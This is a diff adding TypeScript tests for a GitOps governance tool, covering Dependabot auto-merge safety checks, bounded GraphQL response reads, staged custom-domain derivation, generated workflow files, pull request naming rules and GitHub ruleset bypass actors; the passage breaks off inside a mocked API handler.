+  assert.equal(installScriptGuard.safeForAutoMerge, false)
+  assert.ok(installScriptGuard.reasons.includes('package-lifecycle-script-modified:package.json'))
+
+  const soakGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: 'pnpm-lock.yaml' }],
+    commitMessages: ['chore(deps): security update for GHSA-1234-abcd-5678'],
+    latestPoolCommitAt: '2026-07-01T05:00:00Z',
+    latestHumanDevCommitAt: recentHumanDev,
+    nowUtc: now,
+    policy: defaultPromote
+  })
+  assert.equal(soakGuard.safeForAutoMerge, false)
+  assert.equal(soakGuard.hasSecurityAlert, true)
+  assert.ok(soakGuard.reasons.includes('pool-soak-time-pending'))
+
+  const dormantGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: 'pnpm-lock.yaml' }],
+    commitMessages: ['chore(deps): bump lodash from 4.17.20 to 4.17.21'],
+    latestPoolCommitAt: oldPool,
+    latestHumanDevCommitAt: '2026-01-01T00:00:00Z',
+    nowUtc: now,
+    policy: defaultPromote
+  })
+  assert.equal(dormantGuard.safeForAutoMerge, false)
+  assert.equal(dormantGuard.dormant, true)
+  assert.ok(dormantGuard.reasons.includes('repo-dormant'))
+
+  const rollingBody = buildDependabotRollingPrBody({
+    owner: 'eggysh',
+    repo: 'platform',
+    issueNumber: 19,
+    commits: [{ sha: '1234567abcdef', message: 'chore(deps): bump zod from 3.23.0 to 3.23.8' }],
+    changedFiles: [{ filename: 'package.json' }, { filename: 'pnpm-lock.yaml' }],
+    policy: defaultPromote,
+    guard: soakGuard
+  })
+  assert.match(rollingBody, /issues:\n- chore: dependabot \(#19\)/)
+  assert.match(rollingBody, /commits:\n- chore\(deps\): bump zod from 3\.23\.0 to 3\.23\.8 \(1234567\)/)
+  assert.match(rollingBody, /Security Advisory Fast-Track/)
+  assert.ok(rollingBody.endsWith(DEPENDABOT_ROLLING_PR_MARKER))
+})
+
+test('createGitopsGitHubClient.graphql returns structured failure on bounded body read error and codec trims truncated governance fields', async () => {
+  // 1. graphql() returns structured failure object instead of rejecting when body read fails (>10 MiB)
+  const originalFetch = globalThis.fetch
+  try {
+    globalThis.fetch = (async () =>
+      new Response('x'.repeat(10 * 1024 * 1024 + 16), {
+        status: 200,
+        headers: { 'Content-Type': 'application/json' },
+      })) as typeof fetch
+    const gh = createGitopsGitHubClient({
+      token: 'ghs_test_token',
+      repository: 'eggysh/core',
+      apiUrl: 'https://api.github.com',
+      graphqlUrl: 'https://api.github.com/graphql',
+      serverUrl: 'https://github.com',
+    })
+    const res = await gh.graphql('{ viewer { login } }')
+    assert.equal(res.status, 200)
+    assert.equal(res.ok, false)
+    assert.equal(res.data, null)
+    assert.ok(Array.isArray(res.errors) && res.errors.length === 1)
+    assert.match(String((res.errors[0] as { message?: string })?.message ?? ''), /limit|10/i)
+  } finally {
+    globalThis.fetch = originalFetch
+  }
+
+  // 2. Governance commitMessage/commitDescription boundary space after truncation is trimmed canonically
+  const baseState = PresetsModule.createDefaultEggyCreatePresetState()
+  assert.ok(baseState.governance)
+  const stateWithBoundarySpaces: PresetsModule.EggyCreatePresetState = {
+    ...baseState,
+    governance: {
+      ...baseState.governance,
+      commitMessage: `${'a'.repeat(139)} b`,
+      commitDescription: `${'a'.repeat(499)} b`,
+    },
+  }
+  const payload1 = PresetsModule.encodeEggyCreatePresetPayload(stateWithBoundarySpaces)
+  const decoded1 = decodeEggyCreatePresetToken(payload1)
+  assert.ok(decoded1.governance)
+  assert.equal(decoded1.governance.commitMessage, 'a'.repeat(139))
+  assert.equal(decoded1.governance.commitDescription, 'a'.repeat(499))
+  const payload2 = PresetsModule.encodeEggyCreatePresetPayload(decoded1)
+  assert.equal(payload2, payload1, 'Canonical preset payload must remain stable across round-trip')
+})
+
+test('Single-level TLS custom domain derivation, .github/eggy.json metadata, and project-type eggy/*.md blueprints', () => {
+  // 1. Registrable root domain & 4-stage single-level Cloudflare Universal SSL safe subdomains
+  assert.equal(PresetsModule.deriveRegistrableRootDomain('docs.eggy.sh'), 'eggy.sh')
+  assert.equal(PresetsModule.deriveRegistrableRootDomain('docs.startupku.co.id'), 'startupku.co.id')
+  assert.deepEqual(PresetsModule.resolveFourStageCustomDomains('https://eggy.sh/'), {
+    root: 'eggy.sh',
+    production: 'eggy.sh',
+    staging: 'stg.eggy.sh',
+    hotfix: 'hot.eggy.sh',
+    development: 'dev.eggy.sh',
+  })
+  assert.deepEqual(PresetsModule.resolveFourStageCustomDomains('https://docs.eggy.sh/'), {
+    root: 'eggy.sh',
+    production: 'docs.eggy.sh',
+    staging: 'docs-stg.eggy.sh',
+    hotfix: 'docs-hot.eggy.sh',
+    development: 'docs-dev.eggy.sh',
+  })
+  assert.deepEqual(PresetsModule.resolveFourStageCustomDomains('https://api-stg.eggy.sh'), {
+    root: 'eggy.sh',
+    production: 'api.eggy.sh',
+    staging: 'api-stg.eggy.sh',
+    hotfix: 'api-hot.eggy.sh',
+    development: 'api-dev.eggy.sh',
+  })
+  const docsPreview = PresetsModule.resolveCustomDomainSubdomainsPreview({
+    rootDomain: 'docs.eggy.sh',
+  })
+  assert.ok(docsPreview)
+  assert.equal(docsPreview.root, 'eggy.sh')
+  assert.equal(docsPreview.prodHost, 'docs.eggy.sh')
+  assert.equal(docsPreview.stgHost, 'docs-stg.eggy.sh')
+  assert.equal(docsPreview.hotfixHost, 'docs-hot.eggy.sh')
+  assert.equal(docsPreview.devHost, 'docs-dev.eggy.sh')
+
+  // 2. Non-web npm-library & github-action .github/eggy.json + tailored eggy/*.md
+  const libCfg = {
+    ...createDefaultUserConfiguration('npm-library'),
+    owner: 'eggysh',
+    repoName: 'core',
+  }
+  const libArtifacts = generateAllConfigurationArtifacts(libCfg)
+  const libEggy = JSON.parse(
+    libArtifacts.find((f) => f.path === '.github/eggy.json')?.content ?? '{}'
+  ) as Record<string, unknown>
+  assert.equal(libEggy.projectType, 'npm-library')
+  assert.equal(libEggy.publishPackage, true)
+  assert.equal(libEggy.npmRegistry, 'npmjs')
+  assert.equal(libEggy.domains, null)
+  const libProdMd = libArtifacts.find((f) => f.path === 'eggy/PRODUCTION_READINESS.md')?.content ?? ''
+  assert.match(libProdMd, /Production Package & CLI Security/)
+  assert.ok(!libProdMd.includes('eggy-cli'))
+  const libStackMd = libArtifacts.find((f) => f.path === 'eggy/THIRD_PARTY_STACK.md')?.content ?? ''
+  assert.match(libStackMd, /Zero-Cost Governance, CI, & Distribution Stack/)
+
+  const actionCfg = {
+    ...createDefaultUserConfiguration('github-action'),
+    owner: 'eggysh',
+    repoName: 'gitops',
+  }
+  const actionArtifacts = generateAllConfigurationArtifacts(actionCfg)
+  const actionEggy = JSON.parse(
+    actionArtifacts.find((f) => f.path === '.github/eggy.json')?.content ?? '{}'
+  ) as Record<string, unknown>
+  assert.equal(actionEggy.projectType, 'github-action')
+  assert.equal(actionEggy.publishPackage, false)
+  assert.equal(actionEggy.domains, null)
+  const actionProdMd =
+    actionArtifacts.find((f) => f.path === 'eggy/PRODUCTION_READINESS.md')?.content ?? ''
+  assert.match(actionProdMd, /Production GitHub Action Security/)
+
+  // 3. Web frontend with custom service subdomain persists 4-stage domains into .github/eggy.json & GITFLOW_STRICT.md
+  const docsCfg = {
+    ...createDefaultUserConfiguration('frontend'),
+    owner: 'eggysh',
+    repoName: 'docs',
+    domains: {
+      production: 'docs.eggy.sh',
+    },
+  }
+  const docsArtifacts = generateAllConfigurationArtifacts(docsCfg)
+  const docsEggy = JSON.parse(
+    docsArtifacts.find((f) => f.path === '.github/eggy.json')?.content ?? '{}'
+  ) as { projectType?: string; domains?: Record<string, string> }
+  assert.equal(docsEggy.projectType, 'frontend')
+  assert.deepEqual(docsEggy.domains, {
+    production: 'docs.eggy.sh',
+    staging: 'docs-stg.eggy.sh',
+    hotfix: 'docs-hot.eggy.sh',
+    development: 'docs-dev.eggy.sh',
+  })
+  const docsGitflow = docsArtifacts.find((f) => f.path === 'eggy/GITFLOW_STRICT.md')?.content ?? ''
+  const docsBacktickTokens = new Set(Array.from(docsGitflow.matchAll(/`([^`]+)`/g), (m) => m[1]))
+  assert.ok(docsBacktickTokens.has('https://docs-stg.eggy.sh'))
+  assert.ok(docsBacktickTokens.has('https://docs.eggy.sh'))
+
+  // 4. Service subdomains > 32 chars remain distinct (up to 59 chars) and > 59 chars return null
+  const labelA = 'abcdefghijklmnopqrstuvwxyzabcdefx'
+  const labelB = 'abcdefghijklmnopqrstuvwxyzabcdefy'
+  const resolvedA = PresetsModule.resolveFourStageCustomDomains(`${labelA}.eggy.sh`)
+  const resolvedB = PresetsModule.resolveFourStageCustomDomains(`${labelB}.eggy.sh`)
+  assert.equal(resolvedA?.staging, `${labelA}-stg.eggy.sh`)
+  assert.equal(resolvedB?.staging, `${labelB}-stg.eggy.sh`)
+  assert.notEqual(resolvedA?.staging, resolvedB?.staging)
+  assert.equal(PresetsModule.resolveFourStageCustomDomains(`${'a'.repeat(60)}.eggy.sh`), null)
+  assert.equal(
+    PresetsModule.deriveRegistrableRootDomain('https://docs.eggy.sh//////path:8443'),
+    'eggy.sh'
+  )
+
+  // 5. Non-web CLI with explicitly selected stack integration keeps integration setup docs; without integrations references package.yml
+  const cliBase = createDefaultUserConfiguration('cli')
+  const cliWithCacheCfg = {
+    ...cliBase,
+    owner: 'eggysh',
+    repoName: 'cached-cli',
+    stack: {
+      ...cliBase.stack!,
+      cache: 'upstash-redis' as const,
+    },
+  }
+  const cliWithCacheArtifacts = generateAllConfigurationArtifacts(cliWithCacheCfg)
+  const cliWithCacheSetup =
+    cliWithCacheArtifacts.find((f) => f.path === 'eggy/FEATURES_SETUP.md')?.content ?? ''
+  const cliWithCacheStack =
+    cliWithCacheArtifacts.find((f) => f.path === 'eggy/THIRD_PARTY_STACK.md')?.content ?? ''
+  assert.ok(cliWithCacheSetup.includes('Upstash Serverless Redis'))
+  assert.ok(cliWithCacheStack.includes('Upstash'))
+
+  const bareLibSetup =
+    libArtifacts.find((f) => f.path === 'eggy/FEATURES_SETUP.md')?.content ?? ''
+  const bareLibStack =
+    libArtifacts.find((f) => f.path === 'eggy/THIRD_PARTY_STACK.md')?.content ?? ''
+  assert.ok(libArtifacts.some((f) => f.path === '.github/workflows/release.yml'))
+  assert.ok(bareLibSetup.includes('.github/workflows/release.yml'))
+  assert.ok(bareLibStack.includes('.github/workflows/release.yml'))
+
+  const appLibArtifacts = generateAllConfigurationArtifacts({
+    ...createDefaultUserConfiguration('npm-library'),
+    owner: 'eggysh',
+    repoName: 'app-mode-lib',
+    workflowMode: 'app',
+  })
+  assert.ok(appLibArtifacts.some((f) => f.path === '.github/workflows/package.yml'))
+  assert.ok(
+    (appLibArtifacts.find((f) => f.path === 'eggy/FEATURES_SETUP.md')?.content ?? '').includes(
+      '.github/workflows/package.yml'
+    )
+  )
+  assert.ok(
+    (appLibArtifacts.find((f) => f.path === 'eggy/THIRD_PARTY_STACK.md')?.content ?? '').includes(
+      '.github/workflows/package.yml'
+    )
+  )
+
+  const appActionArtifacts = generateAllConfigurationArtifacts({
+    ...createDefaultUserConfiguration('github-action'),
+    owner: 'eggysh',
+    repoName: 'app-mode-action',
+    workflowMode: 'app',
+  })
+  const appActionPaths = new Set(appActionArtifacts.map((f) => f.path))
+  const appActionThirdParty =
+    appActionArtifacts.find((f) => f.path === 'eggy/THIRD_PARTY_STACK.md')?.content ?? ''
+  const appActionFeatures =
+    appActionArtifacts.find((f) => f.path === 'eggy/FEATURES_SETUP.md')?.content ?? ''
+  assert.equal(appActionThirdParty.includes('.github/workflows/github-marketplace-release.yml'), false)
+  assert.equal(appActionFeatures.includes('.github/workflows/github-marketplace-release.yml'), false)
+  for (const docText of [appActionThirdParty, appActionFeatures]) {
+    for (const match of docText.matchAll(/\.github\/workflows\/([a-z0-9-]+\.yml)/g)) {
+      assert.equal(
+        appActionPaths.has(`.github/workflows/${match[1]}`),
+        true,
+        `expected referenced workflow .github/workflows/${match[1]} to exist in appActionArtifacts`
+      )
+    }
+  }
+
+  // 6. Generated SEO policy does not misclassify 2-label production apex domains like studio-dev.com as stage hosts
+  //    and keeps preview/hyphenated-stage hosts noindex regardless of canonical equality
+  const blueprintCode =
+    docsArtifacts.find((f) => f.path === 'eggy/scaffolding/integrations-blueprint.ts')?.content ?? ''
+  assert.ok(blueprintCode.includes('isHyphenatedStageSubdomain'))
+  assert.ok(blueprintCode.includes('const hasSubdomain = hostParts.length > rootLabelCount'))
+  assert.ok(!blueprintCode.includes('/^[a-z0-9-]+-(?:dev|stg|staging|hot|hotfix|preview)'))
+  assert.ok(!blueprintCode.includes('(!canonicalHost || host !== canonicalHost) &&\n    host.endsWith'))
+
+  // 7. Public suffix boundaries (`example.com.cn`, `docs.info.fr`, `school.k12.ca.us`),
+  //    preserved consecutive hyphens (`api--docs.eggy.sh`), preserved dotted production host (`docs.api.eggy.sh`),
+  //    explicit 60-char domain map retention, and npmRegistry/publishPackage gating across ALL workflow modes
+  assert.equal(PresetsModule.deriveRegistrableRootDomain('example.com.cn'), 'example.com.cn')
+  const cnResolved = PresetsModule.resolveFourStageCustomDomains('example.com.cn')
+  assert.deepEqual(cnResolved, {
+    root: 'example.com.cn',
+    production: 'example.com.cn',
+    staging: 'stg.example.com.cn',
+    hotfix: 'hot.example.com.cn',
+    development: 'dev.example.com.cn',
+  })
+  assert.equal(PresetsModule.deriveRegistrableRootDomain('docs.info.fr'), 'info.fr')
+  assert.deepEqual(PresetsModule.resolveFourStageCustomDomains('docs.info.fr'), {
+    root: 'info.fr',
+    production: 'docs.info.fr',
+    staging: 'docs-stg.info.fr',
+    hotfix: 'docs-hot.info.fr',
+    development: 'docs-dev.info.fr',
+  })
+  assert.equal(PresetsModule.deriveRegistrableRootDomain('school.k12.ca.us'), 'school.k12.ca.us')
+  assert.deepEqual(PresetsModule.resolveFourStageCustomDomains('school.k12.ca.us'), {
+    root: 'school.k12.ca.us',
+    production: 'school.k12.ca.us',
+    staging: 'stg.school.k12.ca.us',
+    hotfix: 'hot.school.k12.ca.us',
+    development: 'dev.school.k12.ca.us',
+  })
+  assert.deepEqual(PresetsModule.resolveFourStageCustomDomains('api--docs.eggy.sh'), {
+    root: 'eggy.sh',
+    production: 'api--docs.eggy.sh',
+    staging: 'api--docs-stg.eggy.sh',
+    hotfix: 'api--docs-hot.eggy.sh',
+    development: 'api--docs-dev.eggy.sh',
+  })
+  assert.notEqual(
+    PresetsModule.resolveFourStageCustomDomains('api--docs.eggy.sh')?.staging,
+    PresetsModule.resolveFourStageCustomDomains('api-docs.eggy.sh')?.staging
+  )
+  assert.deepEqual(PresetsModule.resolveFourStageCustomDomains('docs.api.eggy.sh'), {
+    root: 'eggy.sh',
+    production: 'docs.api.eggy.sh',
+    staging: 'docs-api-stg.eggy.sh',
+    hotfix: 'docs-api-hot.eggy.sh',
+    development: 'docs-api-dev.eggy.sh',
+  })
+
+  const longLabelProd = `${'a'.repeat(60)}.eggy.sh`
+  const explicitLongDomainEggy = JSON.parse(
+    generateAllConfigurationArtifacts({
+      ...createDefaultUserConfiguration('web-frontend'),
+      owner: 'acme',
+      repoName: 'long-domain-web',
+      domains: {
+        production: longLabelProd,
+        staging: 'stg.eggy.sh',
+        hotfix: 'hot.eggy.sh',
+        development: 'dev.eggy.sh',
+      },
+    }).find((f) => f.path === '.github/eggy.json')?.content ?? '{}'
+  ) as { domains?: Record<string, string> }
+  assert.deepEqual(explicitLongDomainEggy.domains, {
+    production: longLabelProd,
+    staging: 'stg.eggy.sh',
+    hotfix: 'hot.eggy.sh',
+    development: 'dev.eggy.sh',
+  })
+
+  const coolifyBase = createDefaultUserConfiguration('backend')
+  const coolifyPlaceholderCfg = {
+    ...coolifyBase,
+    owner: 'acme',
+    repoName: 'api-coolify',
+    coolify: {
+      ...coolifyBase.coolify!,
+      appDomain: 'api.example.com',
+      userDomain: 'acme.com',
+    },
+  }
+  const coolifyArtifacts = generateAllConfigurationArtifacts(coolifyPlaceholderCfg)
+  const coolifyEggy = JSON.parse(
+    coolifyArtifacts.find((f) => f.path === '.github/eggy.json')?.content ?? '{}'
+  ) as { domains?: Record<string, string> }
+  assert.equal(coolifyEggy.domains?.production, 'acme.com')
+  assert.equal(coolifyEggy.domains?.staging, 'stg.acme.com')
+
+  const ghOnlyLibPkgYml =
+    generateAllConfigurationArtifacts({
+      ...createDefaultUserConfiguration('npm-library'),
+      owner: 'acme',
+      repoName: 'gh-lib',
+      workflowMode: 'app',
+      npmRegistry: 'github',
+    }).find((f) => f.path === '.github/workflows/package.yml')?.content ?? ''
+  assert.ok(!ghOnlyLibPkgYml.includes('publish-npmjs:'))
+  assert.ok(ghOnlyLibPkgYml.includes('npmRegistry === "npmjs"'))
+  assert.ok(ghOnlyLibPkgYml.includes('npm publish "$TARBALL_PATH" --registry "https://npm.pkg.github.com"'))
+  assert.ok(!ghOnlyLibPkgYml.includes('pnpm pack --silent'))
+
+  const disabledLibPkgYml =
+    generateAllConfigurationArtifacts({
+      ...createDefaultUserConfiguration('npm-library'),
+      owner: 'acme',
+      repoName: 'disabled-lib',
+      workflowMode: 'app',
+      publishPackage: false,
+    }).find((f) => f.path === '.github/workflows/package.yml')?.content ?? ''
+  assert.ok(!disabledLibPkgYml.includes('publish-npmjs:'))
+
+  for (const mode of ['split-actions', 'unified-action'] as const) {
+    const ghOnlyStandaloneRelease =
+      generateAllConfigurationArtifacts({
+        ...createDefaultUserConfiguration('npm-library'),
+        owner: 'acme',
+        repoName: `gh-${mode}`,
+        workflowMode: mode,
+        npmRegistry: 'github',
+      }).find((f) => f.path === '.github/workflows/release.yml')?.content ?? ''
+    assert.ok(!ghOnlyStandaloneRelease.includes('publish-npmjs:'), `expected ${mode} npmRegistry=github to omit publish-npmjs`)
+    assert.ok(ghOnlyStandaloneRelease.includes('TARBALL="$(pnpm pack --out "%s-%v.tgz" | tail -n 1)"'), `expected ${mode} release.yml to pack via pnpm pack --out`)
+    assert.ok(ghOnlyStandaloneRelease.includes('npm publish "$TARBALL" --registry "https://npm.pkg.github.com"'), `expected ${mode} release.yml to target GitHub Packages explicitly`)
+    assert.ok(!ghOnlyStandaloneRelease.includes('pnpm pack --silent'), `expected ${mode} release.yml never to emit pnpm pack --silent`)
+    assert.ok(!ghOnlyStandaloneRelease.includes('pnpm publish "$TARBALL"'), `expected ${mode} release.yml never to emit pnpm publish "$TARBALL"`)
+
+    const disabledStandaloneRelease =
+      generateAllConfigurationArtifacts({
+        ...createDefaultUserConfiguration('npm-library'),
+        owner: 'acme',
+        repoName: `disabled-${mode}`,
+        workflowMode: mode,
+        publishPackage: false,
+      }).find((f) => f.path === '.github/workflows/release.yml')?.content ?? ''
+    assert.ok(!disabledStandaloneRelease.includes('publish-npmjs:'), `expected ${mode} publishPackage=false to omit publish-npmjs`)
+  }
+
+  // Dedicated package.yml flag in split-actions mode + real multi-label ccTLDs (co.ke, com.pk)
+  const dedicatedPkgStack = BlueprintsModule.buildThirdPartyStackMarkdown({
+    repoName: 'dedicated-cli',
+    owner: 'acme',
+    mainBranch: 'main',
+    devBranch: 'dev',
+    projectType: 'cli',
+    workflowMode: 'split-actions',
+    hasDedicatedPackageWorkflow: true,
+    hasShadcn: false,
+    hasNextJs: false,
+    hasBackend: false,
+    auth: cliBase.auth!,
+    email: cliBase.email!,
+    monitoring: cliBase.monitoring!,
+    stack: cliBase.stack!,
+  })
+  assert.ok(dedicatedPkgStack.includes('.github/workflows/package.yml'))
+  assert.ok(!dedicatedPkgStack.includes('.github/workflows/release.yml'))
+
+  const dedicatedPkgFeatures = buildFeaturesGuideMarkdown({
+    repoName: 'dedicated-cli',
+    auth: cliBase.auth!,
+    email: cliBase.email!,
+    monitoring: cliBase.monitoring!,
+    stack: cliBase.stack!,
+    projectType: 'cli',
+    workflowMode: 'split-actions',
+    hasDedicatedPackageWorkflow: true,
+  })
+  assert.ok(dedicatedPkgFeatures.includes('.github/workflows/{ci,codeql,package,release}.yml'))
+  assert.ok(dedicatedPkgFeatures.includes('via `.github/workflows/package.yml`'))
+
+  const keDomains = PresetsModule.resolveFourStageCustomDomains('example.co.ke')
+  assert.equal(keDomains?.production, 'example.co.ke')
+  assert.equal(keDomains?.staging, 'stg.example.co.ke')
+  const pkDomains = PresetsModule.resolveFourStageCustomDomains('example.com.pk')
+  assert.equal(pkDomains?.production, 'example.com.pk')
+  assert.equal(pkDomains?.staging, 'stg.example.com.pk')
+  assert.equal(PresetsModule.resolveFourStageCustomDomains('example.co.ae')?.staging, 'stg.example.co.ae')
+  assert.equal(PresetsModule.resolveFourStageCustomDomains('api.com.ae')?.staging, 'api-stg.com.ae')
+
+  // Full Public Suffix List (ICANN + wildcards + exceptions) & explicit prod hostname preservation
+  assert.equal(PresetsModule.deriveRegistrableRootDomain('example.co.rs'), 'example.co.rs')
+  assert.equal(PresetsModule.resolveFourStageCustomDomains('example.co.rs')?.staging, 'stg.example.co.rs')
+  const rsAppPreview = PresetsModule.resolveCustomDomainSubdomainsPreview({
+    ...PresetsModule.createDefaultDomainSubdomainConfig(),
+    rootDomain: 'example.co.rs',
+    prodSubdomainMode: 'app',
+  })
+  assert.equal(rsAppPreview?.prodHost, 'app.example.co.rs')
+  assert.equal(rsAppPreview?.stgHost, 'stg.example.co.rs')
+  assert.equal(PresetsModule.deriveRegistrableRootDomain('foo.bar.ck'), 'foo.bar.ck')
+  assert.equal(PresetsModule.deriveRegistrableRootDomain('sub.www.ck'), 'www.ck')
+  assert.equal(PresetsModule.deriveRegistrableRootDomain('sub.city.kawasaki.jp'), 'city.kawasaki.jp')
+  assert.equal(
+    PresetsModule.deriveRegistrableRootDomain('sub.ward.kawasaki.jp'),
+    'sub.ward.kawasaki.jp'
+  )
+  const explicitDevProd = PresetsModule.resolveExplicitFourStageDomains({
+    production: 'shop-dev.example.com',
+  })
+  assert.equal(explicitDevProd?.production, 'shop-dev.example.com')
+  assert.equal(explicitDevProd?.staging, 'shop-dev-stg.example.com')
+  assert.equal(explicitDevProd?.hotfix, 'shop-dev-hot.example.com')
+  assert.equal(explicitDevProd?.development, 'shop-dev-dev.example.com')
+  const explicitSubProd = PresetsModule.resolveExplicitFourStageDomains({
+    production: 'dev.example.com',
+  })
+  assert.equal(explicitSubProd?.production, 'dev.example.com')
+  assert.equal(explicitSubProd?.staging, 'dev-stg.example.com')
+  assert.equal(explicitSubProd?.hotfix, 'dev-hot.example.com')
+  assert.equal(explicitSubProd?.development, 'dev-dev.example.com')
+  const explicitOverrideProd = PresetsModule.resolveExplicitFourStageDomains({
+    production: 'dev.example.com',
+    staging: 'preview.example.com',
+    development: 'sandbox.example.com',
+  })
+  assert.equal(explicitOverrideProd?.production, 'dev.example.com')
+  assert.equal(explicitOverrideProd?.staging, 'preview.example.com')
+  assert.equal(explicitOverrideProd?.hotfix, 'dev-hot.example.com')
+  assert.equal(explicitOverrideProd?.development, 'sandbox.example.com')
+})
+
+test('validatePullRequest enforces 1:1 Issue/PR title <-> work branch slug & resolveEggyAppSlugForUrl maps all 5 stages', () => {
+  const exactMatch = validatePullRequest({
+    prTitle: 'perf: fast github dashboard load',
+    prBody: 'issues:\n- perf: fast github dashboard load (#26)',
+    baseRef: 'dev',
+    headRef: 'perf/fast-github-dashboard-load',
+    linkedIssues: [
+      { number: 26, title: 'perf: fast github dashboard load', state: 'open', isPullRequest: false },
+    ],
+  })
+  assert.equal(exactMatch.ok, true, exactMatch.errors.join('; '))
+
+  const collisionSuffixMatch = validatePullRequest({
+    prTitle: 'feat: init feat',
+    prBody: 'issues:\n- feat: init feat (#12)',
+    baseRef: 'dev',
+    headRef: 'feat/init-feat-12',
+    linkedIssues: [{ number: 12, title: 'feat: init feat', state: 'open', isPullRequest: false }],
+  })
+  assert.equal(collisionSuffixMatch.ok, true, collisionSuffixMatch.errors.join('; '))
+
+  const systemSyncMatch = validatePullRequest({
+    prTitle: 'chore: sync main (v0.1.0) into dev',
+    prBody: 'issues:\n- chore: sync main (v0.1.0) into dev (#99)',
+    baseRef: 'dev',
+    headRef: 'chore/sync-main-v0-1-0',
+    isSameRepo: true,
+    linkedIssues: [
+      { number: 99, title: 'chore: sync main (v0.1.0) into dev', state: 'open', isPullRequest: false },
+    ],
+  })
+  assert.equal(systemSyncMatch.ok, true, systemSyncMatch.errors.join('; '))
+
+  const forkSyncBypass = validatePullRequest({
+    prTitle: 'chore: update docs',
+    prBody: 'issues:\n- chore: update docs (#100)',
+    baseRef: 'dev',
+    headRef: 'chore/sync-unrelated',
+    isSameRepo: false,
+    linkedIssues: [
+      { number: 100, title: 'chore: update docs', state: 'open', isPullRequest: false },
+    ],
+  })
+  assert.equal(forkSyncBypass.ok, false)
+  assert.match(forkSyncBypass.errors.join('\n'), /must match Issue\/Pull Request title .* 1:1/)
+
+  const mismatchedDevPr = validatePullRequest({
+    prTitle: 'perf: eliminate blocking GitHub fetch waterfall on dashboard load',
+    prBody: 'issues:\n- perf: eliminate blocking GitHub fetch waterfall on dashboard load (#26)',
+    baseRef: 'dev',
+    headRef: 'perf/fast-github-dashboard-load',
+    linkedIssues: [
+      {
+        number: 26,
+        title: 'perf: eliminate blocking GitHub fetch waterfall on dashboard load',
+        state: 'open',
+        isPullRequest: false,
+      },
+    ],
+  })
+  assert.equal(mismatchedDevPr.ok, false)
+  assert.match(mismatchedDevPr.errors.join('\n'), /must match Issue\/Pull Request title .* 1:1/)
+
+  const mismatchedReleasePr = validatePullRequest({
+    prTitle: 'fix: patch checkout timeout',
+    prBody: 'issues:\n- fix: patch checkout timeout (#40)',
+    baseRef: 'release/v0.1.0',
+    headRef: 'fix/other-slug',
+    linkedIssues: [
+      { number: 40, title: 'fix: patch checkout timeout', state: 'open', isPullRequest: false },
+    ],
+  })
+  assert.equal(mismatchedReleasePr.ok, false)
+  assert.match(mismatchedReleasePr.errors.join('\n'), /expected branch 'fix\/patch-checkout-timeout'/)
+
+  assert.equal(EGGY_STAGE_ENVIRONMENTS.local.appSlug, 'eggysh-local')
+  assert.equal(EGGY_STAGE_ENVIRONMENTS.dev.apiUrl, 'https://api-dev.eggy.sh')
+  assert.equal(EGGY_STAGE_ENVIRONMENTS.stg.apiUrl, 'https://api-stg.eggy.sh')
+  assert.equal(EGGY_STAGE_ENVIRONMENTS.hot.apiUrl, 'https://api-hot.eggy.sh')
+  assert.equal(EGGY_STAGE_ENVIRONMENTS.prod.apiUrl, 'https://api.eggy.sh')
+  assert.equal(resolveEggyAppSlugForUrl('http://localhost:3000'), 'eggysh-local')
+  assert.equal(resolveEggyAppSlugForUrl('http://localhost:3001'), 'eggysh-local')
+  assert.equal(resolveEggyAppSlugForUrl('https://api-dev.eggy.sh'), 'eggysh-dev')
+  assert.equal(resolveEggyAppSlugForUrl('https://dev.eggy.sh'), 'eggysh-dev')
+  assert.equal(resolveEggyAppSlugForUrl('https://api-stg.eggy.sh'), 'eggysh-stg')
+  assert.equal(resolveEggyAppSlugForUrl('https://stg.eggy.sh'), 'eggysh-stg')
+  assert.equal(resolveEggyAppSlugForUrl('https://api-hot.eggy.sh'), 'eggysh-hot')
+  assert.equal(resolveEggyAppSlugForUrl('https://hot.eggy.sh'), 'eggysh-hot')
+  assert.equal(resolveEggyAppSlugForUrl('https://api.eggy.sh'), 'eggysh')
+  assert.equal(resolveEggyAppSlugForUrl('https://eggy.sh'), 'eggysh')
+})
+
+test('applyRepositoryGovernance fails closed on Free-plan 403, filters multi-app bypass_actors, and protects pool update rule', async () => {
+  // 1. Dependabot pool ruleset includes `update` restriction when Eggy App bypass actors exist
+  const poolWithBypass = buildRulesetPayloads({
+    mode: 'personal',
+    mainBranch: 'main',
+    devBranch: 'dev',
+    dependabotPoolBranch: 'chore/dependabot',
+    eggyAppIds: [6149935, 6300614]
+  }).find((r) => r.name === 'Eggy dependabot Pool Protection')
+  assert.ok(poolWithBypass)
+  assert.equal(
+    poolWithBypass.rules.some((r) => r.type === 'update'),
+    true
+  )
+
+  const poolWithoutBypass = buildRulesetPayloads({
+    mode: 'personal',
+    mainBranch: 'main',
+    devBranch: 'dev',
+    dependabotPoolBranch: 'chore/dependabot'
+  }).find((r) => r.name === 'Eggy dependabot Pool Protection')
+  assert.ok(poolWithoutBypass)
+  assert.equal(
+    poolWithoutBypass.rules.some((r) => r.type === 'update'),
+    false
+  )
+
+  // 2. Multi-app 422 filtering preserves ALL installed Eggy App IDs when 1 candidate is uninstalled
+  const installedIds = new Set([6149935, 6300614])
+  const finalActorsByPath = new Map<string, number[]>()
+  const multiGh = {
+    repository: 'eggysh/demo',
+    async rest<T = unknown>(
+      path: string,
+      opts?: { method?: string; body?: unknown }
+    ): Promise<{ ok: boolean; status: number; data: T }> {
+      if (path === '/repos/eggysh/demo') {
+        return { ok: true, status: 200, data: { default_branch: 'main', private: false } as T }
+      }
+      if (path === '/repos/eggysh/demo/git/ref/heads/dev') {
+        return { ok: true, status: 200, data: { object: { sha: 'abc1234' } } as T }
+      }
+      if (path.startsWith('/repos/eggysh/demo/rulesets?')) {
+        return {
+          ok: true,
+          status: 200,
+          data: [
+            { id: 1, name: 'Eggy main Protection' },
+            { id: 2, name: 'Eggy dev Protection' },
+            { id: 3, name: 'Eggy release Protection' },
+            { id: 4, name: 'Eggy SemVer Tag Protection' },
+            { id: 5, name: 'Eggy Floating Tag Protection' },
+            { id: 6, name: 'Eggy dependabot Pool Protection' }
+          ] as T
+        }
+      }
+      if (opts?.method === 'PUT' && path.startsWith('/repos/eggysh/demo/rulesets/')) {
+        const body = opts.body as { bypass_actors?: Array<{ actor_id: number }> }
+        const actors = Array.isArray(body?.bypass_actors) ? body.bypass_actors : []
+        if (actors.some((a) => !installedIds.has(a.actor_id))) {
+          return { ok: false, status: 422, data: { message: 'Integration not installed' } as T }
+        }
